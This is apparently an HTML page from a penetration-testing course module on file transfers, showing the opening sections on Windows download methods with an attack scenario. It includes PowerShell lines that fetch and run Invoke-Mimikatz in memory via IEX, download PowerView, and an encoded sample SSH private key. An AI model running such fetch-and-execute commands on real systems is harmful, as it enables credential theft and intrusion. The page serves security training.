@@ -1,0 +1,1347 @@
+<!doctype html>
+<html lang="id" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark light">
+<title>File Transfers · HTB Academy Library</title>
+<meta name="description" content="There are many situations when transferring files to or from a target system is necessary. Let&#39;s imagine the following scenario: Setting the Stage During an engagement, we gain remote code execution (RCE) on an IIS web…">
+<link rel="icon" href="../../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/inter.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/space-grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/main.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+<link rel="stylesheet" href="../../assets/css/pages.css">
+<link rel="stylesheet" href="../../assets/css/article.css">
+<link rel="stylesheet" href="../../assets/css/responsive.css">
+<script>
+try{var t=localStorage.getItem('htb-portal-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}
+</script>
+</head>
+<body class="page-module" data-base="../../" data-page="module">
+<a class="skip-link" href="#main">Lewati ke konten</a>
+<div class="app">
+  <aside class="sidebar" id="sidebar" aria-label="Navigasi utama">
+    <div class="sidebar-inner">
+      <a class="brand" href="../../index.html" aria-label="HTB Academy Library, dashboard">
+        <span class="brand-mark"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3 5 6v5c0 4.4 2.9 8.2 7 10 4.1-1.8 7-5.6 7-10V6z"/><path d="m9 12 2 2 4-4"/></svg><span class="brand-prompt">&gt;_</span></span>
+        <span class="brand-text"><strong>HTB Academy</strong><small>Learning Library</small></span>
+      </a>
+      <nav class="nav-main"><a href="../../index.html"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg><span>Dashboard</span></a><a href="../../modules/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg><span>Modul</span></a><a href="../../paths/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="6" cy="19" r="2"/><circle cx="18" cy="5" r="2"/><path d="M8 19h5a3 3 0 0 0 3-3V8"/><path d="M6 17V9a4 4 0 0 1 4-4h2"/></svg><span>Learning Path</span></a><a href="../../bookmarks/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg><span>Bookmark</span></a></nav>
+      <div class="side-section">
+        <div class="side-label">Kategori</div>
+        <div class="side-cats"><a class="side-cat" href="../../modules/?category=defensive"><span class="cat-dot cat-defensive"></span>Defensive</a><a class="side-cat" href="../../modules/?category=offensive"><span class="cat-dot cat-offensive"></span>Offensive</a><a class="side-cat" href="../../modules/?category=general"><span class="cat-dot cat-general"></span>General</a><a class="side-cat" href="../../modules/?category=purple"><span class="cat-dot cat-purple"></span>Purple</a></div>
+      </div>
+      <div class="side-section side-paths">
+        <div class="side-label">Learning path</div>
+        <a class="side-link" href="../../paths/">Lihat semua path <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></a>
+      </div>
+      <div class="sidebar-foot">
+        <div class="side-actions">
+          <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+          <span class="local-badge"><span class="dot"></span> Bookmark tersimpan lokal</span>
+        </div>
+      </div>
+    </div>
+  </aside>
+  <div class="app-main">
+    <header class="topbar">
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-label="Buka navigasi" aria-controls="sidebar" aria-expanded="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 7h16"/><path d="M4 12h16"/><path d="M4 17h16"/></svg></button>
+      <div class="topbar-title">File Transfers</div>
+      <button class="search-trigger" type="button" data-search-open aria-label="Cari modul dan materi">
+        <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><span>Cari modul atau materi…</span><kbd>Ctrl K</kbd>
+      </button>
+      <div class="topbar-right">
+        <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+      </div>
+    </header>
+    <main id="main" class="main">
+<nav class="breadcrumb"><a href="../../index.html">Dashboard</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/">Modul</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/?category=offensive">Offensive</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><span>File Transfers</span></nav>
+
+<header class="module-hero">
+  <div class="module-hero-main">
+    <div class="module-badges"><a class="badge cat-path" href="../../modules/?path=penetration-tester">Penetration Tester</a><a class="badge cat-path" href="../../modules/?path=crest-cct-app-preparation">CREST CCT APP Preparation</a><a class="badge cat-path" href="../../modules/?path=crest-cct-inf-preparation">CREST CCT INF Preparation</a></div>
+    <h1>File Transfers</h1>
+    <p class="module-summary">There are many situations when transferring files to or from a target system is necessary. Let&#39;s imagine the following scenario: Setting the Stage During an engagement, we gain remote code execution (RCE) on an IIS web…</p>
+    <div class="module-meta">
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m12 2 9 5-9 5-9-5z"/><path d="m3 12 9 5 9-5"/><path d="m3 17 9 5 9-5"/></svg>9 bagian</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>±51 menit</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></svg>9 gambar</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg>11.302 kata</span>
+    </div>
+    <div class="module-actions">
+      <button class="btn btn-primary" type="button" data-bookmark="file-transfers" aria-pressed="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> <span>Bookmark</span></button>
+      <a class="btn btn-ghost" href="../../downloads/file-transfers.md" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh .md</a>
+      <button class="btn btn-ghost" type="button" data-print><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 9V3h12v6"/><rect x="4" y="9" width="16" height="8" rx="2"/><path d="M6 17h12v4H6z"/></svg> Cetak</button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-layout">
+  <article class="article" id="article">
+    <section class="lesson" id="section-1" data-section="1"><div class="lesson-kicker">Bagian 01</div><h1>File Transfers<a class="anchor" href="#section-1" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>There are many situations when transferring files to or from a target system is necessary. Let's imagine the following scenario:</p>
+<div class="card bg-light">
+    <div class="card-body">
+	  <p class="mb-0"></p><p style="font-size:24px"><strong>Setting the Stage</strong></p>
+<p>During an engagement, we gain remote code execution (RCE) on an IIS web server via an unrestricted file upload vulnerability. We upload a web shell initially and then send ourselves a reverse shell to enumerate the system further in an attempt to escalate privileges. We attempt to use PowerShell to transfer <a href="https://github.com/PowerShellMafia/PowerSploit/blob/master/Privesc/PowerUp.ps1" target="_blank" rel="noopener noreferrer">PowerUp.ps1</a> (a PowerShell script to enumerate privilege escalation vectors), but PowerShell is blocked by the <a href="https://docs.microsoft.com/en-us/windows/security/threat-protection/windows-defender-application-control/windows-defender-application-control" target="_blank" rel="noopener noreferrer">Application Control Policy</a>. We perform our local enumeration manually and find that we have <a href="https://docs.microsoft.com/en-us/troubleshoot/windows-server/windows-security/seimpersonateprivilege-secreateglobalprivilege" target="_blank" rel="noopener noreferrer">SeImpersonatePrivilege</a>. We need to transfer a binary to our target machine to escalate privileges using the <a href="https://github.com/itm4n/PrintSpoofer" target="_blank" rel="noopener noreferrer">PrintSpoofer</a> tool. We then try to use <a href="https://docs.microsoft.com/en-us/windows-server/administration/windows-commands/certutil" target="_blank" rel="noopener noreferrer">Certutil</a> to download the file we compiled ourselves directly from our own GitHub, but the organization has strong web content filtering in place. We cannot access websites such as GitHub, Dropbox, Google Drive, etc., that can be used to transfer files. Next, we set up an FTP Server and tried to use the Windows FTP client to transfer files, but the network firewall blocked outbound traffic for port 21 (TCP). We tried to use the <a href="https://github.com/SecureAuthCorp/impacket/blob/master/examples/smbserver.py" target="_blank" rel="noopener noreferrer">Impacket smbserver</a> tool to create a folder, and we found that outgoing traffic to TCP port 445 (SMB) was allowed. We used this file transfer method to successfully copy the binary onto our target machine and accomplish our goal of escalating privileges to an administrator-level user. </p>
+</div><p></p>
+</div>
+<p>Understanding different ways to perform file transfers and how networks operate can help us accomplish our goals during an assessment. We must be aware of host controls that may prevent our actions, like application whitelisting or AV/EDR blocking specific applications or activities. File transfers are also affected by network devices such as Firewalls, IDS, or IPS which can monitor or block particular ports or uncommon operations.</p>
+<p>File transfer is a core feature of any operating system, and many tools exist to achieve this. However, many of these tools may be blocked or monitored by diligent administrators, and it is worth reviewing a range of techniques that may be possible in a given environment.</p>
+<p>This module covers techniques that leverage tools and applications commonly available on Windows and Linux systems. The list of techniques is not exhaustive. The information within this module can also be used as a reference guide when working through other HTB Academy modules, as many of the in-module exercises will require us to transfer files to/from a target host or to/from the provided Pwnbox. Target Windows and Linux machines are provided to complete a few hands-on exercises as part of the module. It is worth utilizing these targets to experiment with as many of the techniques demonstrated in the module sections as possible. Observe the nuances between the different transfer methods and note down situations where they would be helpful. Once you have completed this module, try out the various techniques in other HTB Academy modules and boxes and labs on the HTB main platform.</p>
+</div></section>
+<section class="lesson" id="section-2" data-section="2"><div class="lesson-kicker">Bagian 02</div><h1>Windows File Transfer Methods<a class="anchor" href="#section-2" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-2-h2-1" class="anchored">Introduction</h2>
+<p>The Windows operating system has evolved over the past few years, and new versions come with different utilities for file transfer operations. Understanding file transfer in Windows can help both attackers and defenders. Attackers can use various file transfer methods to operate and avoid being caught. Defenders can learn how these methods work to monitor and create the corresponding policies to avoid being compromised. Let's use the <a href="https://www.microsoft.com/en-us/security/blog/2019/07/08/dismantling-a-fileless-campaign-microsoft-defender-atp-next-gen-protection-exposes-astaroth-attack/" target="_blank" rel="noopener noreferrer">Microsoft Astaroth Attack</a> blog post as an example of an advanced persistent threat (APT).</p>
+<p>The blog post starts out talking about <a href="https://www.microsoft.com/en-us/security/blog/2018/01/24/now-you-see-me-exposing-fileless-malware/" target="_blank" rel="noopener noreferrer">fileless threats</a>. The term <code>fileless</code> suggests that a threat doesn't come in a file, they use legitimate tools built into a system to execute an attack. This doesn't mean that there's not a file transfer operation. As discussed later in this section, the file is not "present" on the system but runs in memory.</p>
+<p>The <code>Astaroth attack</code> generally followed these steps: A malicious link in a spear-phishing email led to an LNK file. When double-clicked, the LNK file caused the execution of the <a href="https://docs.microsoft.com/en-us/windows/win32/wmisdk/wmic" target="_blank" rel="noopener noreferrer">WMIC tool</a> with the "/Format" parameter, which allowed the download and execution of malicious JavaScript code. The JavaScript code, in turn, downloads payloads by abusing the <a href="https://docs.microsoft.com/en-us/windows/win32/bits/bitsadmin-tool" target="_blank" rel="noopener noreferrer">Bitsadmin tool</a>.</p>
+<p>All the payloads were base64-encoded and decoded using the Certutil tool resulting in a few DLL files. The <a href="https://docs.microsoft.com/en-us/windows-server/administration/windows-commands/regsvr32" target="_blank" rel="noopener noreferrer">regsvr32</a> tool was then used to load one of the decoded DLLs, which decrypted and loaded other files until the final payload, Astaroth, was injected into the <code>Userinit</code> process. Below is a graphical depiction of the attack.</p>
+<p><img class="md-image" src="../../assets/media/f0/f0768f5036d43f03.webp" alt="Flowchart of a spear-phishing attack using WMIC, Bitsadmin, Certutil, and Regsvr32 to execute and inject malicious DLLs." width="1597" height="1324" loading="lazy" decoding="async" data-full="../../assets/media/f0/f0768f5036d43f03.webp" data-caption="Flowchart of a spear-phishing attack using WMIC, Bitsadmin, Certutil, and Regsvr32 to execute and inject malicious DLLs."></p>
+<p><a href="https://www.microsoft.com/en-us/security/blog/wp-content/uploads/2019/08/fig1a-astaroth-attack-chain.png" target="_blank" rel="noopener noreferrer">Image source</a></p>
+<p>This is an excellent example of multiple methods for file transfer and the threat actor using those methods to bypass defenses.</p>
+<p>This section will discuss using some native Windows tools for download and upload operations. Later in the module, we'll discuss <code>Living Off The Land</code> binaries on Windows &amp; Linux and how to use them to perform file transfer operations.</p>
+<hr>
+<h2 id="section-2-h2-2" class="anchored">Download Operations</h2>
+<p>We have access to the machine <code>MS02</code>, and we need to download a file from our <code>Pwnbox</code> machine. Let's see how we can accomplish this using multiple File Download methods.</p>
+<p><img class="md-image" src="../../assets/media/5b/5b785f8af5d851fa.webp" alt="Network diagram showing a Windows PC, Layer 2 switch, firewall, cloud, and Linux PC." width="757" height="299" loading="lazy" decoding="async" data-full="../../assets/media/5b/5b785f8af5d851fa.webp" data-caption="Network diagram showing a Windows PC, Layer 2 switch, firewall, cloud, and Linux PC."></p>
+<h2 id="section-2-h2-3" class="anchored">PowerShell Base64 Encode &amp; Decode</h2>
+<p>Depending on the file size we want to transfer, we can use different methods that do not require network communication. If we have access to a terminal, we can encode a file to a base64 string, copy its contents from the terminal and perform the reverse operation, decoding the file in the original content. Let's see how we can do this with PowerShell.</p>
+<p>An essential step in using this method is to ensure the file you encode and decode is correct. We can use <a href="https://man7.org/linux/man-pages/man1/md5sum.1.html" target="_blank" rel="noopener noreferrer">md5sum</a>, a program that calculates and verifies 128-bit MD5 checksums. The MD5 hash functions as a compact digital fingerprint of a file, meaning a file should have the same MD5 hash everywhere. Let's attempt to transfer a sample ssh key. It can be anything else, from our Pwnbox to the Windows target.</p>
+<h4>Pwnbox Check SSH Key MD5 Hash</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">md5sum id_rsa
+
+4e301756a07ded0a2dd6953abf015278  id_rsa
+</code></pre></div><h4>Pwnbox Encode SSH Key to Base64</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">cat id_rsa |base64 -w 0;echo
+
+LS0tLS1CRUdJTiBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0KYjNCbGJuTnphQzFyWlhrdGRqRUFBQUFBQkc1dmJtVUFBQUFFYm05dVpRQUFBQUFBQUFBQkFBQUFsd0FBQUFkemMyZ3RjbgpOaEFBQUFBd0VBQVFBQUFJRUF6WjE0dzV1NU9laHR5SUJQSkg3Tm9Yai84YXNHRUcxcHpJbmtiN2hIMldRVGpMQWRYZE9kCno3YjJtd0tiSW56VmtTM1BUR3ZseGhDVkRRUmpBYzloQ3k1Q0duWnlLM3U2TjQ3RFhURFY0YUtkcXl0UTFUQXZZUHQwWm8KVWh2bEo5YUgxclgzVHUxM2FRWUNQTVdMc2JOV2tLWFJzSk11dTJONkJoRHVmQThhc0FBQUlRRGJXa3p3MjFwTThBQUFBSApjM05vTFhKellRQUFBSUVBeloxNHc1dTVPZWh0eUlCUEpIN05vWGovOGFzR0VHMXB6SW5rYjdoSDJXUVRqTEFkWGRPZHo3CmIybXdLYkluelZrUzNQVEd2bHhoQ1ZEUVJqQWM5aEN5NUNHblp5SzN1Nk40N0RYVERWNGFLZHF5dFExVEF2WVB0MFpvVWgKdmxKOWFIMXJYM1R1MTNhUVlDUE1XTHNiTldrS1hSc0pNdXUyTjZCaER1ZkE4YXNBQUFBREFRQUJBQUFBZ0NjQ28zRHBVSwpFdCtmWTZjY21JelZhL2NEL1hwTlRsRFZlaktkWVFib0ZPUFc5SjBxaUVoOEpyQWlxeXVlQTNNd1hTWFN3d3BHMkpvOTNPCllVSnNxQXB4NlBxbFF6K3hKNjZEdzl5RWF1RTA5OXpodEtpK0pvMkttVzJzVENkbm92Y3BiK3Q3S2lPcHlwYndFZ0dJWVkKZW9VT2hENVJyY2s5Q3J2TlFBem9BeEFBQUFRUUNGKzBtTXJraklXL09lc3lJRC9JQzJNRGNuNTI0S2NORUZ0NUk5b0ZJMApDcmdYNmNoSlNiVWJsVXFqVEx4NmIyblNmSlVWS3pUMXRCVk1tWEZ4Vit0K0FBQUFRUURzbGZwMnJzVTdtaVMyQnhXWjBNCjY2OEhxblp1SWc3WjVLUnFrK1hqWkdqbHVJMkxjalRKZEd4Z0VBanhuZEJqa0F0MExlOFphbUt5blV2aGU3ekkzL0FBQUEKUVFEZWZPSVFNZnQ0R1NtaERreWJtbG1IQXRkMUdYVitOQTRGNXQ0UExZYzZOYWRIc0JTWDJWN0liaFA1cS9yVm5tVHJRZApaUkVJTW84NzRMUkJrY0FqUlZBQUFBRkhCc1lXbHVkR1Y0ZEVCamVXSmxjbk53WVdObEFRSURCQVVHCi0tLS0tRU5EIE9QRU5TU0ggUFJJVkFURSBLRVktLS0tLQo=
+</code></pre></div><p>We can copy this content and paste it into a Windows PowerShell terminal and use some PowerShell functions to decode it.</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">PS C:\htb&gt; [IO.File]<span class="hljs-number">::</span>WriteAllBytes<span class="hljs-punctuation">(</span><span class="hljs-string">"C:<span class="hljs-char escape_">\U</span>sers<span class="hljs-char escape_">\P</span>ublic<span class="hljs-char escape_">\i</span>d_rsa"</span>, [Convert]<span class="hljs-number">::F</span>romBase64String<span class="hljs-punctuation">(</span><span class="hljs-string">"LS0tLS1CRUdJTiBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0KYjNCbGJuTnphQzFyWlhrdGRqRUFBQUFBQkc1dmJtVUFBQUFFYm05dVpRQUFBQUFBQUFBQkFBQUFsd0FBQUFkemMyZ3RjbgpOaEFBQUFBd0VBQVFBQUFJRUF6WjE0dzV1NU9laHR5SUJQSkg3Tm9Yai84YXNHRUcxcHpJbmtiN2hIMldRVGpMQWRYZE9kCno3YjJtd0tiSW56VmtTM1BUR3ZseGhDVkRRUmpBYzloQ3k1Q0duWnlLM3U2TjQ3RFhURFY0YUtkcXl0UTFUQXZZUHQwWm8KVWh2bEo5YUgxclgzVHUxM2FRWUNQTVdMc2JOV2tLWFJzSk11dTJONkJoRHVmQThhc0FBQUlRRGJXa3p3MjFwTThBQUFBSApjM05vTFhKellRQUFBSUVBeloxNHc1dTVPZWh0eUlCUEpIN05vWGovOGFzR0VHMXB6SW5rYjdoSDJXUVRqTEFkWGRPZHo3CmIybXdLYkluelZrUzNQVEd2bHhoQ1ZEUVJqQWM5aEN5NUNHblp5SzN1Nk40N0RYVERWNGFLZHF5dFExVEF2WVB0MFpvVWgKdmxKOWFIMXJYM1R1MTNhUVlDUE1XTHNiTldrS1hSc0pNdXUyTjZCaER1ZkE4YXNBQUFBREFRQUJBQUFBZ0NjQ28zRHBVSwpFdCtmWTZjY21JelZhL2NEL1hwTlRsRFZlaktkWVFib0ZPUFc5SjBxaUVoOEpyQWlxeXVlQTNNd1hTWFN3d3BHMkpvOTNPCllVSnNxQXB4NlBxbFF6K3hKNjZEdzl5RWF1RTA5OXpodEtpK0pvMkttVzJzVENkbm92Y3BiK3Q3S2lPcHlwYndFZ0dJWVkKZW9VT2hENVJyY2s5Q3J2TlFBem9BeEFBQUFRUUNGKzBtTXJraklXL09lc3lJRC9JQzJNRGNuNTI0S2NORUZ0NUk5b0ZJMApDcmdYNmNoSlNiVWJsVXFqVEx4NmIyblNmSlVWS3pUMXRCVk1tWEZ4Vit0K0FBQUFRUURzbGZwMnJzVTdtaVMyQnhXWjBNCjY2OEhxblp1SWc3WjVLUnFrK1hqWkdqbHVJMkxjalRKZEd4Z0VBanhuZEJqa0F0MExlOFphbUt5blV2aGU3ekkzL0FBQUEKUVFEZWZPSVFNZnQ0R1NtaERreWJtbG1IQXRkMUdYVitOQTRGNXQ0UExZYzZOYWRIc0JTWDJWN0liaFA1cS9yVm5tVHJRZApaUkVJTW84NzRMUkJrY0FqUlZBQUFBRkhCc1lXbHVkR1Y0ZEVCamVXSmxjbk53WVdObEFRSURCQVVHCi0tLS0tRU5EIE9QRU5TU0ggUFJJVkFURSBLRVktLS0tLQo="</span><span class="hljs-punctuation">)</span><span class="hljs-punctuation">)</span>
+</code></pre></div><p>Finally, we can confirm if the file was transferred successfully using the <a href="https://docs.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/get-filehash?view=powershell-7.2" target="_blank" rel="noopener noreferrer">Get-FileHash</a> cmdlet, which does the same thing that <code>md5sum</code> does.</p>
+<h4>Confirming the MD5 Hashes Match</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">Get-FileHash</span> C:\Users\Public\id_rsa <span class="hljs-literal">-Algorithm</span> md5
+
+Algorithm       Hash                                                                   Path
+<span class="hljs-literal">---------</span>       <span class="hljs-literal">----</span>                                                                   <span class="hljs-literal">----</span>
+MD5             <span class="hljs-number">4</span>E301756A07DED0A2DD6953ABF015278                                       C:\Users\Public\id_rsa
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> While this method is convenient, it's not always possible to use. Windows Command Line utility (cmd.exe) has a maximum string length of 8,191 characters. Also, a web shell may error if you attempt to send extremely large strings. </p>
+    </div>
+</div>
+<hr>
+<h2 id="section-2-h2-4" class="anchored">PowerShell Web Downloads</h2>
+<p>Most companies allow <code>HTTP</code> and <code>HTTPS</code> outbound traffic through the firewall to allow employee productivity. Leveraging these transportation methods for file transfer operations is very convenient. Still, defenders can use Web filtering solutions to prevent access to specific website categories, block the download of file types (like .exe), or only allow access to a list of whitelisted domains in more restricted networks.</p>
+<p>PowerShell offers many file transfer options. In any version of PowerShell, the <a href="https://docs.microsoft.com/en-us/dotnet/api/system.net.webclient?view=net-5.0" target="_blank" rel="noopener noreferrer">System.Net.WebClient</a> class can be used to download a file over <code>HTTP</code>, <code>HTTPS</code> or <code>FTP</code>. The following <a href="https://docs.microsoft.com/en-us/dotnet/api/system.net.webclient?view=net-6.0" target="_blank" rel="noopener noreferrer">table</a> describes WebClient methods for downloading data from a resource:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Method</strong></th>
+<th><strong>Description</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><a href="https://docs.microsoft.com/en-us/dotnet/api/system.net.webclient.openread?view=net-6.0" target="_blank" rel="noopener noreferrer">OpenRead</a></td>
+<td>Returns the data from a resource as a <a href="https://docs.microsoft.com/en-us/dotnet/api/system.io.stream?view=net-6.0" target="_blank" rel="noopener noreferrer">Stream</a>.</td>
+</tr>
+<tr>
+<td><a href="https://docs.microsoft.com/en-us/dotnet/api/system.net.webclient.openreadasync?view=net-6.0" target="_blank" rel="noopener noreferrer">OpenReadAsync</a></td>
+<td>Returns the data from a resource without blocking the calling thread.</td>
+</tr>
+<tr>
+<td><a href="https://docs.microsoft.com/en-us/dotnet/api/system.net.webclient.downloaddata?view=net-6.0" target="_blank" rel="noopener noreferrer">DownloadData</a></td>
+<td>Downloads data from a resource and returns a Byte array.</td>
+</tr>
+<tr>
+<td><a href="https://docs.microsoft.com/en-us/dotnet/api/system.net.webclient.downloaddataasync?view=net-6.0" target="_blank" rel="noopener noreferrer">DownloadDataAsync</a></td>
+<td>Downloads data from a resource and returns a Byte array without blocking the calling thread.</td>
+</tr>
+<tr>
+<td><a href="https://docs.microsoft.com/en-us/dotnet/api/system.net.webclient.downloadfile?view=net-6.0" target="_blank" rel="noopener noreferrer">DownloadFile</a></td>
+<td>Downloads data from a resource to a local file.</td>
+</tr>
+<tr>
+<td><a href="https://docs.microsoft.com/en-us/dotnet/api/system.net.webclient.downloadfileasync?view=net-6.0" target="_blank" rel="noopener noreferrer">DownloadFileAsync</a></td>
+<td>Downloads data from a resource to a local file without blocking the calling thread.</td>
+</tr>
+<tr>
+<td><a href="https://docs.microsoft.com/en-us/dotnet/api/system.net.webclient.downloadstring?view=net-6.0" target="_blank" rel="noopener noreferrer">DownloadString</a></td>
+<td>Downloads a String from a resource and returns a String.</td>
+</tr>
+<tr>
+<td><a href="https://docs.microsoft.com/en-us/dotnet/api/system.net.webclient.downloadstringasync?view=net-6.0" target="_blank" rel="noopener noreferrer">DownloadStringAsync</a></td>
+<td>Downloads a String from a resource without blocking the calling thread.</td>
+</tr>
+</tbody>
+</table></div><p>Let's explore some examples of those methods for downloading files using PowerShell.</p>
+<h4>PowerShell DownloadFile Method</h4>
+<p>We can specify the class name <code>Net.WebClient</code> and the method <code>DownloadFile</code> with the parameters corresponding to the URL of the target file to download and the output file name.</p>
+<h4>File Download</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-comment"># Example: (New-Object Net.WebClient).DownloadFile('&lt;Target File URL&gt;','&lt;Output File Name&gt;')</span>
+<span class="hljs-built_in">PS</span> C:\htb&gt; (<span class="hljs-built_in">New-Object</span> Net.WebClient).DownloadFile(<span class="hljs-string">'https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/dev/Recon/PowerView.ps1'</span>,<span class="hljs-string">'C:\Users\Public\Downloads\PowerView.ps1'</span>)
+
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-comment"># Example: (New-Object Net.WebClient).DownloadFileAsync('&lt;Target File URL&gt;','&lt;Output File Name&gt;')</span>
+<span class="hljs-built_in">PS</span> C:\htb&gt; (<span class="hljs-built_in">New-Object</span> Net.WebClient).DownloadFileAsync(<span class="hljs-string">'https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1'</span>, <span class="hljs-string">'C:\Users\Public\Downloads\PowerViewAsync.ps1'</span>)
+</code></pre></div><h4>PowerShell DownloadString - Fileless Method</h4>
+<p>As we previously discussed, fileless attacks work by using some operating system functions to download the payload and execute it directly. PowerShell can also be used to perform fileless attacks. Instead of downloading a PowerShell script to disk, we can run it directly in memory using the <a href="https://docs.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/invoke-expression?view=powershell-7.2" target="_blank" rel="noopener noreferrer">Invoke-Expression</a> cmdlet or the alias <code>IEX</code>.</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">PS C:\htb&gt; IEX (<span class="hljs-title class_">New</span>-<span class="hljs-title class_">Object</span> <span class="hljs-title class_">Net</span>.<span class="hljs-title class_">WebClient</span>).<span class="hljs-title class_">DownloadString</span>(<span class="hljs-string">'https://raw.githubusercontent.com/EmpireProject/Empire/master/data/module_source/credentials/Invoke-Mimikatz.ps1'</span>)
+</code></pre></div><p><code>IEX</code> also accepts pipeline input.</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">PS C:\htb&gt; (<span class="hljs-title class_">New</span>-<span class="hljs-title class_">Object</span> <span class="hljs-title class_">Net</span>.<span class="hljs-title class_">WebClient</span>).<span class="hljs-title class_">DownloadString</span>(<span class="hljs-string">'https://raw.githubusercontent.com/EmpireProject/Empire/master/data/module_source/credentials/Invoke-Mimikatz.ps1'</span>) | IEX
+</code></pre></div><h4>PowerShell Invoke-WebRequest</h4>
